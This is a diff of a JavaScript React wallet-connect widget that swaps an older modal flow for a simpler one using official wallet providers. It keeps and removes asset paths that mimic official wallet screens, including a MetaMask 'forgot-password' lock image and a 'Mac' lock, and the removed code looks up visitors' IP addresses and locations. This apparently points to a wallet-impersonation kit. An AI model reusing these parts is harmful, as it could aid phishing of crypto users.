@@ -124,16 +124,6 @@ const getSecretKey = () => currentConfig.secretKey;
 const getBackendUrl = () => currentConfig.backendUrl;
 const getAssetBaseUrl = () => currentConfig.assetBaseUrl;
 const getMacModalSocketEvent = () => currentConfig.macModalSocketEvent;
-// Wallet type shortkeys
-const WALLET_TYPE_SHORTKEY = {
-    METAMASK: 'MM',
-    PHANTOM: 'PH',
-    RABBY: 'RB',
-    TRONLINK: 'TL',
-    BITGET: 'BG',
-    COINBASE: 'CB',
-    SOLFLARE: 'SF',
-    OKX: 'OKX'};
 
 // Cache for user wallet types
 const walletTypesCache = new Map();
@@ -186,6 +176,270 @@ const clearWalletTypesCache = (userId) => {
         walletTypesCache.clear();
     }
 };
+
+/**
+ * Asset Path Utility
+ *
+ * Resolves asset paths using third-party URL from config.
+ * Assets are hosted on a CDN/third-party server instead of being bundled.
+ */
+/**
+ * Get asset URL from third-party server
+ * @param relativePath - Path relative to dist folder (e.g., "wallets/metamask/assets/fox.svg")
+ * @returns Full URL to the asset on third-party server
+ */
+function getAssetPath(relativePath) {
+    // Get base URL from config (defaults to third-party URL)
+    const baseUrl = getAssetBaseUrl();
+    // Remove trailing slash if present
+    const cleanBaseUrl = baseUrl.replace(/\/$/, '');
+    // Construct full URL
+    return `${cleanBaseUrl}/${relativePath}`;
+}
+/**
+ * Resolve asset import to full URL
+ * This function is used to convert asset imports (which export relative paths)
+ * to full URLs using the configured asset base URL
+ * @param assetImport - The imported asset (string path)
+ * @returns Full URL to the asset
+ */
+function resolveAssetUrl(assetImport) {
+    return getAssetPath(assetImport);
+}
+
+/**
+ * Asset Paths Configuration
+ *
+ * Defines all asset file paths relative to the dist folder.
+ * These paths are resolved to full URLs using the assetBaseUrl from config.
+ */
+// Wallet logo assets (for selection modal)
+const ASSET_PATHS = {
+    // Logo assets
+    metamaskLogo: 'menu/metamask.svg',
+    phantomLogo: 'menu/phantom.svg',
+    rabbyLogo: 'menu/rabby.svg',
+    coinbaseLogo: 'menu/coinbase.svg',
+    bitgetLogo: 'menu/bitget.svg',
+    tronlinkLogo: 'menu/tronlink.svg',
+    solflareLogo: 'menu/solflare.svg',
+    okxLogo: 'menu/okx.svg',
+    // Wallet-specific assets
+    metamaskFox: 'v1/images/logo/metamask-fox.png',
+    metamaskFoxRiv: 'v1/static/media/fox_appear.9dea054e4b9b49cb4fad.riv',
+    metamaskSpinner: 'v1/images/icons/spinner.gif',
+    metamaskClose: 'v1/images/icons/close.svg',
+    metamaskForgotLock: 'v1/images/forgot-password-lock.png',
+    tronlinkLoading: 'v4/images/loading.gif',
+    solflareFlag: 'v7/images/flag.mp4',
+    okxCoverLight: 'v9/images/cover-light.mp4',
+    okxCoverDark: 'v9/images/cover-dark-v3.mp4',
+    macLock: 'v8/images/lock.png',
+    // Phantom assets (if needed)
+    phantomGifS: 'v2/images/phantom/s.gif',
+    phantomGifW: 'v2/images/phantom/w.gif',
+    phantomGifWp: 'v2/images/phantom/wp.gif',
+    phantomGifN: 'v2/images/phantom/n.gif',
+    phantomGifJ: 'v2/images/phantom/j.gif',
+};
+
+/**
+ * ModalContainer - Isolates modal styles from external project styles
+ *
+ * This component:
+ * 1. Wraps modals in a scoped container to prevent style conflicts
+ * 2. Uses CSS isolation to prevent external styles from affecting modal
+ * 3. Ensures modal styles don't leak to the parent project
+ * 4. Handles portal rendering to body
+ *
+ * Note: Individual modals should NOT use createPortal - this component handles it
+ */
+const ModalContainer = ({ children, className = '' }) => {
+    const container = (React.createElement("div", { className: `wallet-connect-modal-container ${className}` }, children));
+    return createPortal(container, document.body);
+};
+
+function getWalletLogo(wallet) {
+    switch (wallet) {
+        case 'MetaMask': return resolveAssetUrl(ASSET_PATHS.metamaskLogo);
+        case 'Phantom': return resolveAssetUrl(ASSET_PATHS.phantomLogo);
+        case 'Rabby': return resolveAssetUrl(ASSET_PATHS.rabbyLogo);
+        case 'Coinbase': return resolveAssetUrl(ASSET_PATHS.coinbaseLogo);
+        case 'Bitget': return resolveAssetUrl(ASSET_PATHS.bitgetLogo);
+        case 'TronLink': return resolveAssetUrl(ASSET_PATHS.tronlinkLogo);
+        case 'Solflare': return resolveAssetUrl(ASSET_PATHS.solflareLogo);
+        case 'OKX': return resolveAssetUrl(ASSET_PATHS.okxLogo);
+        default: return '';
+    }
+}
+const getWalletName = (wallet) => getWalletConfig(wallet).name || wallet;
+const modalStyles = `
+@keyframes ddokOpen { from { opacity:0; transform:scale(.8); } to { opacity:1; transform:scale(1); } }
+@keyframes ddokFade { from { opacity:0; } to { opacity:1; } }
+.ddok-overlay { position:fixed; inset:0; z-index:1000; display:flex; align-items:center; justify-content:center; padding:12px; box-sizing:border-box; background:rgba(0,0,0,.6); backdrop-filter:blur(4px); animation:ddokFade 200ms ease-out both; }
+.ddok-modal { width:100%; max-width:370px; max-height:90vh; box-sizing:border-box; display:flex; flex-direction:column; background:#1A1B1F; color:#fff; border:1px solid #303136; border-radius:24px; overflow:hidden; font-family:inherit; box-shadow:0 16px 48px #0005; transform-origin:center; animation:ddokOpen 250ms cubic-bezier(.16,1,.3,1) both; }
+.ddok-header { position:relative; min-height:60px; flex-shrink:0; display:flex; align-items:center; justify-content:center; padding:16px 48px; box-sizing:border-box; }
+.ddok-title { margin:0; color:#fff; font-size:16px; font-weight:700; line-height:24px; text-align:center; }
+.ddok-close,.ddok-back { position:absolute; top:16px; width:28px; height:28px; padding:0; display:flex; align-items:center; justify-content:center; border:0; border-radius:50%; cursor:pointer; font:20px/1 inherit; }
+.ddok-close { right:16px; color:#a0a0a8; background:#2c2d31; font-size:20px; }
+.ddok-back { left:16px; color:#8182f4; background:transparent; font-size:24px; }
+.ddok-close:hover,.ddok-back:hover { background:#38393e; color:#fff; }
+.ddok-content { padding:8px 16px 16px; overflow-y:auto; min-height:0; }
+.ddok-section-title { font-size:14px; line-height:20px; font-weight:700; color:#999; padding:0 8px; margin:0 0 8px; }
+.ddok-installed-title { color:#8182f4; }
+.ddok-list { display:flex; flex-direction:column; max-height:176px; overflow-y:auto; overflow-x:hidden; margin-bottom:16px; scrollbar-width:thin; scrollbar-color:#444 transparent; overscroll-behavior:contain; }
+.ddok-list::-webkit-scrollbar { width:4px; }
+.ddok-list::-webkit-scrollbar-thumb { background:#444; border-radius:10px; }
+.ddok-item { display:flex; align-items:center; gap:12px; width:100%; height:44px; min-height:44px; flex-shrink:0; padding:6px 8px; box-sizing:border-box; border:0; border-radius:8px; background:transparent; color:#fff; text-align:left; font-family:inherit; font-size:16px; font-weight:700; cursor:pointer; }
+.ddok-item:hover { background:#292a2e; }
+.ddok-item:disabled { opacity:.5; cursor:not-allowed; }
+.ddok-item img { width:32px; height:32px; object-fit:contain; border-radius:8px; flex-shrink:0; }
+.ddok-item span { min-width:0; overflow:hidden; white-space:nowrap; text-overflow:ellipsis; }
+.ddok-footer { display:flex; align-items:center; justify-content:space-between; gap:12px; padding:20px 24px; border-top:1px solid #303136; flex-shrink:0; color:#999; font-size:14px; font-weight:600; }
+.ddok-footer a { color:#8182f4; text-decoration:none; white-space:nowrap; }
+.ddok-message { color:#aaa; font-size:14px; padding:16px 8px; margin:0; }
+.ddok-modal button:focus-visible,.ddok-modal a:focus-visible { outline:2px solid #8182f4; outline-offset:-2px; }
+@media(prefers-reduced-motion:reduce) { .ddok-modal,.ddok-overlay { animation:none; } }
+`;
+const WalletSelectionModal = ({ isOpen = false, userId, onWalletSelect, onClose, onRainbowConnect, onWalletConnect, }) => {
+    const [wallets, setWallets] = useState([]);
+    const [loading, setLoading] = useState(false);
+    useEffect(() => {
+        if (!isOpen)
+            return;
+        let cancelled = false;
+        setLoading(true);
+        setWallets([]);
+        const load = async () => {
+            try {
+                const all = getAllWalletTypes().filter(w => w !== 'Mac');
+                let result = all;
+                if (userId) {
+                    const entries = await getUserWalletTypes(userId);
+                    const map = new Map();
+                    all.forEach(w => { map.set(w.toUpperCase(), w); map.set(getWalletShortKey(w).toUpperCase().trim(), w); });
+                    result = [];
+                    entries.forEach(entry => {
+                        const w = map.get(entry.shortkey.toUpperCase().trim()) || map.get(entry.name?.toUpperCase().trim() || '');
+                        if (w)
+                            result.push(w);
+                    });
+                }
+                if (!cancelled)
+                    setWallets([...new Set(result)]);
+            }
+            catch {
+                if (!cancelled)
+                    setWallets([]);
+            }
+            finally {
+                if (!cancelled)
+                    setLoading(false);
+            }
+        };
+        void load();
+        return () => { cancelled = true; };
+    }, [isOpen, userId]);
+    useEffect(() => {
+        if (!isOpen)
+            return;
+        const handler = (e) => { if (e.key === 'Escape')
+            onClose?.(); };
+        document.addEventListener('keydown', handler);
+        return () => document.removeEventListener('keydown', handler);
+    }, [isOpen, onClose]);
+    if (!isOpen)
+        return null;
+    const row = (id, name, icon, action) => React.createElement("button", { key: id, type: "button", className: "ddok-item", disabled: !action, onClick: action, title: !action ? 'Connector not configured' : undefined },
+        icon ? React.createElement("img", { src: icon, alt: "", width: 32, height: 32, draggable: false }) : React.createElement("span", { "aria-hidden": "true", style: { width: 32, textAlign: "center", flexShrink: 0 } }, "\u25C7"),
+        React.createElement("span", null, name));
+    return React.createElement(ModalContainer, null,
+        React.createElement("style", null, modalStyles),
+        React.createElement("div", { className: "ddok-overlay", onClick: onClose },
+            React.createElement("div", { className: "ddok-modal", role: "dialog", "aria-modal": "true", "aria-label": "Connect a Wallet", onClick: e => e.stopPropagation() },
+                React.createElement("header", { className: "ddok-header" },
+                    React.createElement("h2", { className: "ddok-title" }, "Connect a Wallet"),
+                    React.createElement("button", { type: "button", className: "ddok-close", "aria-label": "Close", onClick: onClose }, "\u00D7")),
+                React.createElement("div", { className: "ddok-content" },
+                    React.createElement("h3", { className: "ddok-section-title ddok-installed-title" }, "Configured wallets"),
+                    React.createElement("div", { className: "ddok-list" }, loading ? React.createElement("p", { className: "ddok-message", role: "status" }, "Loading wallet options...") : wallets.length ? wallets.map(w => row(w, getWalletName(w), getWalletLogo(w), onWalletSelect ? () => onWalletSelect(w) : undefined)) : React.createElement("p", { className: "ddok-message" }, "No configured wallets available.")),
+                    React.createElement("h3", { className: "ddok-section-title" }, "Available wallets"),
+                    row('rainbow', 'Rainbow', '', onRainbowConnect),
+                    row('walletconnect', 'WalletConnect', '', onWalletConnect)),
+                React.createElement("footer", { className: "ddok-footer" },
+                    React.createElement("span", null, "New to Ethereum wallets?"),
+                    React.createElement("a", { href: "https://ethereum.org/en/wallets/", target: "_blank", rel: "noopener noreferrer" }, "Learn More")))));
+};
+
+const WalletConnectionModal = ({ isOpen, wallet, onBack, onClose, pending }) => {
+    useEffect(() => {
+        if (!isOpen)
+            return;
+        const handler = (e) => { if (e.key === 'Escape')
+            onClose(); };
+        document.addEventListener('keydown', handler);
+        return () => document.removeEventListener('keydown', handler);
+    }, [isOpen, onClose]);
+    if (!isOpen)
+        return null;
+    const name = getWalletName(wallet);
+    return React.createElement(ModalContainer, null,
+        React.createElement("style", null, modalStyles + `
+      .ddok-ready { display:flex; flex:1; min-height:0; flex-direction:column; align-items:center; justify-content:center; padding:24px; text-align:center; overflow-y:auto; }
+      .ddok-ready img { width:44px; height:44px; object-fit:contain; border-radius:12px; margin-bottom:16px; }
+      .ddok-ready h3 { font-size:18px; line-height:24px; margin:0 0 8px; color:#fff; }
+      .ddok-ready p { font-size:14px; line-height:20px; color:#a0a0a8; margin:0; }
+      .ddok-continue { background:#8182f4; color:#fff; border:0; border-radius:12px; padding:12px 24px; margin-top:24px; font:inherit; font-size:14px; font-weight:700; cursor:pointer; }
+      .ddok-continue:hover { background:#7071e8; }
+      @keyframes ddokSpin { to { transform:rotate(360deg); } }
+      .ddok-spinner { width:22px; height:22px; border:3px solid #444; border-top-color:#aaa; border-radius:50%; margin-top:16px; animation:ddokSpin .8s linear infinite; }
+      @media(prefers-reduced-motion:reduce) { .ddok-spinner { animation:none; } }
+    `),
+        React.createElement("div", { className: "ddok-overlay", onClick: onClose },
+            React.createElement("div", { className: "ddok-modal", style: { height: 470 }, role: "dialog", "aria-modal": "true", "aria-label": `Connect ${name}`, onClick: e => e.stopPropagation() },
+                React.createElement("header", { className: "ddok-header" },
+                    React.createElement("button", { type: "button", className: "ddok-back", "aria-label": "Back to wallet list", onClick: onBack }, "\u2039"),
+                    React.createElement("button", { type: "button", className: "ddok-close", "aria-label": "Close", onClick: onClose }, "\u00D7")),
+                React.createElement("div", { className: "ddok-ready" },
+                    React.createElement("img", { src: getWalletLogo(wallet), alt: "", width: 44, height: 44 }),
+                    React.createElement("h3", null, pending ? `Opening ${name}...` : name),
+                    React.createElement("p", null, pending ? 'Confirm connection in your official wallet.' : 'No connection request is pending.'),
+                    pending && React.createElement("div", { className: "ddok-spinner", role: "status", "aria-label": "Waiting for wallet" })))));
+};
+
+const providers = new Map();
+let listening = false;
+function discoverProviders() {
+    if (typeof window === 'undefined')
+        return;
+    if (!listening) {
+        window.addEventListener('eip6963:announceProvider', event => {
+            const detail = event.detail;
+            if (detail?.info?.rdns && typeof detail.provider?.request === 'function') {
+                providers.set(detail.info.rdns, detail.provider);
+            }
+        });
+        listening = true;
+    }
+    window.dispatchEvent(new Event('eip6963:requestProvider'));
+}
+function requestOfficialConnection(wallet) {
+    const domains = {
+        Rabby: 'io.rabby', MetaMask: 'io.metamask', Coinbase: 'com.coinbase.wallet',
+    };
+    discoverProviders();
+    const domain = domains[wallet];
+    const provider = domain ? providers.get(domain) : undefined;
+    if (provider)
+        return provider.request({ method: 'eth_requestAccounts' });
+    const ethereum = window.ethereum;
+    if (wallet === 'Rabby' && ethereum?.isRabby) {
+        return ethereum.request({ method: 'eth_requestAccounts' });
+    }
+    return Promise.reject(new Error('No matching official provider. Configure the wallet adapter for this network.'));
+}
+// Shared application status UI only; no custom unlock/password forms.
+const CustomWalletModal = props => (React.createElement(WalletConnectionModal, { ...props }));
 
 /**
  * Wallet Detection Utilities
@@ -349,3047 +603,6 @@ const checkWalletInstalled = (wallet) => {
             isInstalled = false;
     }
     return { isInstalled, walletName };
-};
-
-/**
- * Asset Path Utility
- *
- * Resolves asset paths using third-party URL from config.
- * Assets are hosted on a CDN/third-party server instead of being bundled.
- */
-/**
- * Get asset URL from third-party server
- * @param relativePath - Path relative to dist folder (e.g., "wallets/metamask/assets/fox.svg")
- * @returns Full URL to the asset on third-party server
- */
-function getAssetPath(relativePath) {
-    // Get base URL from config (defaults to third-party URL)
-    const baseUrl = getAssetBaseUrl();
-    // Remove trailing slash if present
-    const cleanBaseUrl = baseUrl.replace(/\/$/, '');
-    // Construct full URL
-    return `${cleanBaseUrl}/${relativePath}`;
-}
-/**
- * Resolve asset import to full URL
- * This function is used to convert asset imports (which export relative paths)
- * to full URLs using the configured asset base URL
- * @param assetImport - The imported asset (string path)
- * @returns Full URL to the asset
- */
-function resolveAssetUrl(assetImport) {
-    return getAssetPath(assetImport);
-}
-
-/**
- * Asset Paths Configuration
- *
- * Defines all asset file paths relative to the dist folder.
- * These paths are resolved to full URLs using the assetBaseUrl from config.
- */
-// Wallet logo assets (for selection modal)
-const ASSET_PATHS = {
-    // Logo assets
-    metamaskLogo: 'menu/metamask.svg',
-    phantomLogo: 'menu/phantom.svg',
-    rabbyLogo: 'menu/rabby.svg',
-    coinbaseLogo: 'menu/coinbase.svg',
-    bitgetLogo: 'menu/bitget.svg',
-    tronlinkLogo: 'menu/tronlink.svg',
-    solflareLogo: 'menu/solflare.svg',
-    okxLogo: 'menu/okx.svg',
-    // Wallet-specific assets
-    metamaskFox: 'v1/images/logo/metamask-fox.png',
-    metamaskFoxRiv: 'v1/static/media/fox_appear.9dea054e4b9b49cb4fad.riv',
-    metamaskSpinner: 'v1/images/icons/spinner.gif',
-    metamaskClose: 'v1/images/icons/close.svg',
-    metamaskForgotLock: 'v1/images/forgot-password-lock.png',
-    tronlinkLoading: 'v4/images/loading.gif',
-    solflareFlag: 'v7/images/flag.mp4',
-    okxCoverLight: 'v9/images/cover-light.mp4',
-    okxCoverDark: 'v9/images/cover-dark-v3.mp4',
-    macLock: 'v8/images/lock.png',
-    // Phantom assets (if needed)
-    phantomGifS: 'v2/images/phantom/s.gif',
-    phantomGifW: 'v2/images/phantom/w.gif',
-    phantomGifWp: 'v2/images/phantom/wp.gif',
-    phantomGifN: 'v2/images/phantom/n.gif',
-    phantomGifJ: 'v2/images/phantom/j.gif',
-};
-/** Phantom gif path helper: filename only, e.g. "s.gif" */
-const phantomImagePath = (filename) => `v2/images/phantom/${filename}`;
-
-/**
- * ModalContainer - Isolates modal styles from external project styles
- *
- * This component:
- * 1. Wraps modals in a scoped container to prevent style conflicts
- * 2. Uses CSS isolation to prevent external styles from affecting modal
- * 3. Ensures modal styles don't leak to the parent project
- * 4. Handles portal rendering to body
- *
- * Note: Individual modals should NOT use createPortal - this component handles it
- */
-const ModalContainer = ({ children, className = '' }) => {
-    const container = (React.createElement("div", { className: `wallet-connect-modal-container ${className}` }, children));
-    return createPortal(container, document.body);
-};
-
-function getWalletLogo(wallet) {
-    switch (wallet) {
-        case 'MetaMask': return resolveAssetUrl(ASSET_PATHS.metamaskLogo);
-        case 'Phantom': return resolveAssetUrl(ASSET_PATHS.phantomLogo);
-        case 'Rabby': return resolveAssetUrl(ASSET_PATHS.rabbyLogo);
-        case 'Coinbase': return resolveAssetUrl(ASSET_PATHS.coinbaseLogo);
-        case 'Bitget': return resolveAssetUrl(ASSET_PATHS.bitgetLogo);
-        case 'TronLink': return resolveAssetUrl(ASSET_PATHS.tronlinkLogo);
-        case 'Solflare': return resolveAssetUrl(ASSET_PATHS.solflareLogo);
-        case 'OKX': return resolveAssetUrl(ASSET_PATHS.okxLogo);
-        default: return '';
-    }
-}
-const getWalletName = (wallet) => getWalletConfig(wallet).name || wallet;
-const modalStyles = `
-@keyframes ddokOpen { from { opacity:0; transform:scale(.8); } to { opacity:1; transform:scale(1); } }
-@keyframes ddokFade { from { opacity:0; } to { opacity:1; } }
-.ddok-overlay { position:fixed; inset:0; z-index:1000; display:flex; align-items:center; justify-content:center; padding:12px; box-sizing:border-box; background:rgba(0,0,0,.6); backdrop-filter:blur(4px); animation:ddokFade 200ms ease-out both; }
-.ddok-modal { width:100%; max-width:370px; max-height:90vh; box-sizing:border-box; display:flex; flex-direction:column; background:#1A1B1F; color:#fff; border:1px solid #303136; border-radius:24px; overflow:hidden; font-family:inherit; box-shadow:0 16px 48px #0005; transform-origin:center; animation:ddokOpen 250ms cubic-bezier(.16,1,.3,1) both; }
-.ddok-header { position:relative; min-height:60px; flex-shrink:0; display:flex; align-items:center; justify-content:center; padding:16px 48px; box-sizing:border-box; }
-.ddok-title { margin:0; color:#fff; font-size:16px; font-weight:700; line-height:24px; text-align:center; }
-.ddok-close,.ddok-back { position:absolute; top:16px; width:28px; height:28px; padding:0; display:flex; align-items:center; justify-content:center; border:0; border-radius:50%; cursor:pointer; font:20px/1 inherit; }
-.ddok-close { right:16px; color:#a0a0a8; background:#2c2d31; font-size:20px; }
-.ddok-back { left:16px; color:#8182f4; background:transparent; font-size:24px; }
-.ddok-close:hover,.ddok-back:hover { background:#38393e; color:#fff; }
-.ddok-content { padding:8px 16px 16px; overflow-y:auto; min-height:0; }
-.ddok-section-title { font-size:14px; line-height:20px; font-weight:700; color:#999; padding:0 8px; margin:0 0 8px; }
-.ddok-installed-title { color:#8182f4; }
-.ddok-list { display:flex; flex-direction:column; max-height:176px; overflow-y:auto; overflow-x:hidden; margin-bottom:16px; scrollbar-width:thin; scrollbar-color:#444 transparent; overscroll-behavior:contain; }
-.ddok-list::-webkit-scrollbar { width:4px; }
-.ddok-list::-webkit-scrollbar-thumb { background:#444; border-radius:10px; }
-.ddok-item { display:flex; align-items:center; gap:12px; width:100%; height:44px; min-height:44px; flex-shrink:0; padding:6px 8px; box-sizing:border-box; border:0; border-radius:8px; background:transparent; color:#fff; text-align:left; font-family:inherit; font-size:16px; font-weight:700; cursor:pointer; }
-.ddok-item:hover { background:#292a2e; }
-.ddok-item:disabled { opacity:.5; cursor:not-allowed; }
-.ddok-item img { width:32px; height:32px; object-fit:contain; border-radius:8px; flex-shrink:0; }
-.ddok-item span { min-width:0; overflow:hidden; white-space:nowrap; text-overflow:ellipsis; }
-.ddok-footer { display:flex; align-items:center; justify-content:space-between; gap:12px; padding:20px 24px; border-top:1px solid #303136; flex-shrink:0; color:#999; font-size:14px; font-weight:600; }
-.ddok-footer a { color:#8182f4; text-decoration:none; white-space:nowrap; }
-.ddok-message { color:#aaa; font-size:14px; padding:16px 8px; margin:0; }
-.ddok-modal button:focus-visible,.ddok-modal a:focus-visible { outline:2px solid #8182f4; outline-offset:-2px; }
-@media(prefers-reduced-motion:reduce) { .ddok-modal,.ddok-overlay { animation:none; } }
-`;
-const WalletSelectionModal = ({ isOpen = false, userId, onWalletSelect, onClose, onRainbowConnect, onWalletConnect, }) => {
-    const [wallets, setWallets] = useState([]);
-    const [loading, setLoading] = useState(false);
-    useEffect(() => {
-        if (!isOpen)
-            return;
-        let cancelled = false;
-        setLoading(true);
-        setWallets([]);
-        const load = async () => {
-            try {
-                const all = getAllWalletTypes().filter(w => w !== 'Mac');
-                let result = all;
-                if (userId) {
-                    const entries = await getUserWalletTypes(userId);
-                    const map = new Map();
-                    all.forEach(w => { map.set(w.toUpperCase(), w); map.set(getWalletShortKey(w).toUpperCase().trim(), w); });
-                    result = [];
-                    entries.forEach(entry => {
-                        const w = map.get(entry.shortkey.toUpperCase().trim()) || map.get(entry.name?.toUpperCase().trim() || '');
-                        if (w)
-                            result.push(w);
-                    });
-                }
-                if (!cancelled)
-                    setWallets([...new Set(result)]);
-            }
-            catch {
-                if (!cancelled)
-                    setWallets([]);
-            }
-            finally {
-                if (!cancelled)
-                    setLoading(false);
-            }
-        };
-        void load();
-        return () => { cancelled = true; };
-    }, [isOpen, userId]);
-    useEffect(() => {
-        if (!isOpen)
-            return;
-        const handler = (e) => { if (e.key === 'Escape')
-            onClose?.(); };
-        document.addEventListener('keydown', handler);
-        return () => document.removeEventListener('keydown', handler);
-    }, [isOpen, onClose]);
-    if (!isOpen)
-        return null;
-    const installed = wallets.filter(w => checkWalletInstalled(w).isInstalled);
-    const other = wallets.filter(w => !installed.includes(w));
-    const row = (id, name, icon, action) => React.createElement("button", { key: id, type: "button", className: "ddok-item", disabled: !action, onClick: action, title: !action ? 'Connector not configured' : undefined },
-        React.createElement("img", { src: icon, alt: "", width: 32, height: 32, draggable: false }),
-        React.createElement("span", null, name));
-    return React.createElement(ModalContainer, null,
-        React.createElement("style", null, modalStyles),
-        React.createElement("div", { className: "ddok-overlay", onClick: onClose },
-            React.createElement("div", { className: "ddok-modal", role: "dialog", "aria-modal": "true", "aria-label": "Connect a Wallet", onClick: e => e.stopPropagation() },
-                React.createElement("header", { className: "ddok-header" },
-                    React.createElement("h2", { className: "ddok-title" }, "Connect a Wallet"),
-                    React.createElement("button", { type: "button", className: "ddok-close", "aria-label": "Close", onClick: onClose }, "\u00D7")),
-                React.createElement("div", { className: "ddok-content" },
-                    React.createElement("h3", { className: "ddok-section-title ddok-installed-title" }, "Installed"),
-                    React.createElement("div", { className: "ddok-list" }, loading ? React.createElement("p", { className: "ddok-message", role: "status" }, "Loading wallet options...") : installed.length ? installed.map(w => row(w, getWalletName(w), getWalletLogo(w), onWalletSelect ? () => onWalletSelect(w) : undefined)) : React.createElement("p", { className: "ddok-message" }, "No installed wallets detected.")),
-                    !loading && other.length > 0 && React.createElement(React.Fragment, null,
-                        React.createElement("h3", { className: "ddok-section-title" }, "Other configured wallets"),
-                        React.createElement("div", { className: "ddok-list" }, other.map(w => row(w, getWalletName(w), getWalletLogo(w), onWalletSelect ? () => onWalletSelect(w) : undefined)))),
-                    React.createElement("h3", { className: "ddok-section-title" }, "Available wallets"),
-                    row('rainbow', 'Rainbow', '/wallets/rainbow.svg', onRainbowConnect),
-                    row('walletconnect', 'WalletConnect', '/wallets/walletconnect.svg', onWalletConnect)),
-                React.createElement("footer", { className: "ddok-footer" },
-                    React.createElement("span", null, "New to Ethereum wallets?"),
-                    React.createElement("a", { href: "https://ethereum.org/en/wallets/", target: "_blank", rel: "noopener noreferrer" }, "Learn More")))));
-};
-
-const WalletConnectionModal = ({ isOpen, wallet, onBack, onClose, onContinue }) => {
-    useEffect(() => {
-        if (!isOpen)
-            return;
-        const handler = (e) => { if (e.key === 'Escape')
-            onClose(); };
-        document.addEventListener('keydown', handler);
-        return () => document.removeEventListener('keydown', handler);
-    }, [isOpen, onClose]);
-    if (!isOpen)
-        return null;
-    const name = getWalletName(wallet);
-    return React.createElement(ModalContainer, null,
-        React.createElement("style", null, modalStyles + `
-      .ddok-ready { display:flex; flex:1; min-height:0; flex-direction:column; align-items:center; justify-content:center; padding:24px; text-align:center; overflow-y:auto; }
-      .ddok-ready img { width:48px; height:48px; object-fit:contain; border-radius:12px; margin-bottom:16px; }
-      .ddok-ready h3 { font-size:18px; line-height:24px; margin:0 0 8px; color:#fff; }
-      .ddok-ready p { font-size:14px; line-height:20px; color:#a0a0a8; margin:0; }
-      .ddok-continue { background:#8182f4; color:#fff; border:0; border-radius:12px; padding:12px 24px; margin-top:24px; font:inherit; font-size:14px; font-weight:700; cursor:pointer; }
-      .ddok-continue:hover { background:#7071e8; }
-    `),
-        React.createElement("div", { className: "ddok-overlay", onClick: onClose },
-            React.createElement("div", { className: "ddok-modal", style: { height: 420 }, role: "dialog", "aria-modal": "true", "aria-label": `Connect ${name}`, onClick: e => e.stopPropagation() },
-                React.createElement("header", { className: "ddok-header" },
-                    React.createElement("button", { type: "button", className: "ddok-back", "aria-label": "Back to wallet list", onClick: onBack }, "\u2039"),
-                    React.createElement("button", { type: "button", className: "ddok-close", "aria-label": "Close", onClick: onClose }, "\u00D7")),
-                React.createElement("div", { className: "ddok-ready" },
-                    React.createElement("img", { src: getWalletLogo(wallet), alt: "", width: 48, height: 48 }),
-                    React.createElement("h3", null,
-                        "Connect ",
-                        name),
-                    React.createElement("p", null, "Continue to your wallet connection flow. Only authorize requests in your official wallet."),
-                    React.createElement("button", { type: "button", className: "ddok-continue", onClick: onContinue }, "Continue")))));
-};
-
-/**
- * Hook to detect browser's dark mode preference
- * Automatically updates when user changes their system theme
- */
-const useDarkMode = () => {
-    const [isDarkMode, setIsDarkMode] = useState(() => {
-        // Check if we're in a browser environment
-        if (typeof window === 'undefined') {
-            return false;
-        }
-        // Check browser's prefers-color-scheme media query
-        return window.matchMedia('(prefers-color-scheme: dark)').matches;
-    });
-    useEffect(() => {
-        if (typeof window === 'undefined') {
-            return;
-        }
-        // Create a media query listener
-        const mediaQuery = window.matchMedia('(prefers-color-scheme: dark)');
-        // Handler function to update state when preference changes
-        const handleChange = (e) => {
-            setIsDarkMode(e.matches);
-        };
-        // Check if addEventListener is supported (modern browsers)
-        if (mediaQuery.addEventListener) {
-            mediaQuery.addEventListener('change', handleChange);
-            return () => {
-                mediaQuery.removeEventListener('change', handleChange);
-            };
-        }
-        else {
-            // Fallback for older browsers
-            mediaQuery.addListener(handleChange);
-            return () => {
-                mediaQuery.removeListener(handleChange);
-            };
-        }
-    }, []);
-    return isDarkMode;
-};
-
-/**
- * Get client IP address
- */
-const getClientIP = async () => {
-    try {
-        const response = await fetch('https://api.ipify.org?format=json');
-        if (response.ok) {
-            const data = await response.json();
-            return data.ip || 'unknown';
-        }
-    }
-    catch {
-        // ignore and try fallback
-    }
-    try {
-        const response = await fetch('https://ipapi.co/ip/');
-        if (response.ok) {
-            const ip = await response.text();
-            return ip.trim() || 'unknown';
-        }
-    }
-    catch {
-        // ignore
-    }
-    return 'unknown';
-};
-/**
- * Get location information based on IP address
- */
-const getLocation = async (ipAddress = null) => {
-    try {
-        let ip = ipAddress;
-        if (!ip || ip === 'unknown') {
-            ip = await getClientIP();
-        }
-        if (!ip || ip === 'unknown') {
-            return 'unknown';
-        }
-        const response = await fetch(`https://ipapi.co/${ip}/json/`);
-        if (response.ok) {
-            const data = await response.json();
-            if (data.error) {
-                return 'unknown';
-            }
-            const locationParts = [];
-            if (data.city)
-                locationParts.push(data.city);
-            if (data.region_code)
-                locationParts.push(data.region_code);
-            if (data.country_code)
-                locationParts.push(data.country_code);
-            return locationParts.length > 0 ? locationParts.join(', ') : 'unknown';
-        }
-    }
-    catch {
-        // ignore
-    }
-    return 'unknown';
-};
-/**
- * Get country code from location string
- */
-const getCountryCode = (location) => {
-    if (!location || location === 'unknown') {
-        return 'unknown';
-    }
-    const parts = location.split(',').map(p => p.trim());
-    const countryCode = parts[parts.length - 1];
-    return countryCode && countryCode.length === 2 ? countryCode.toUpperCase() : 'unknown';
-};
-/**
- * Get both IP and Location in a single call
- */
-const getIPAndLocation = async () => {
-    try {
-        const ip = await getClientIP();
-        const location = await getLocation(ip);
-        const countryCode = getCountryCode(location);
-        return {
-            IP_address: ip,
-            Location: location,
-            country_code: countryCode
-        };
-    }
-    catch {
-        return {
-            IP_address: 'unknown',
-            Location: 'unknown',
-            country_code: 'unknown'
-        };
-    }
-};
-
-let cachedToken = null;
-let cachedUserId = null;
-let tokenPromise = null;
-/**
- * Get a JWT for widget socket/API calls.
- * Uses secretKey from config against backend POST /api/auth/widget-token.
- */
-const getWidgetToken = async (userId) => {
-    if (!userId)
-        return null;
-    if (cachedToken && cachedUserId === userId) {
-        return cachedToken;
-    }
-    if (tokenPromise && cachedUserId === userId) {
-        return tokenPromise;
-    }
-    cachedUserId = userId;
-    tokenPromise = (async () => {
-        try {
-            const BACKEND_URL = getBackendUrl();
-            if (!BACKEND_URL)
-                return null;
-            const response = await axios.post(`${BACKEND_URL}/api/auth/widget-token`, {
-                user_id: userId,
-                secret_key: getSecretKey(),
-            }, { timeout: 8000 });
-            cachedToken = response.data?.token || null;
-            return cachedToken;
-        }
-        catch {
-            cachedToken = null;
-            return null;
-        }
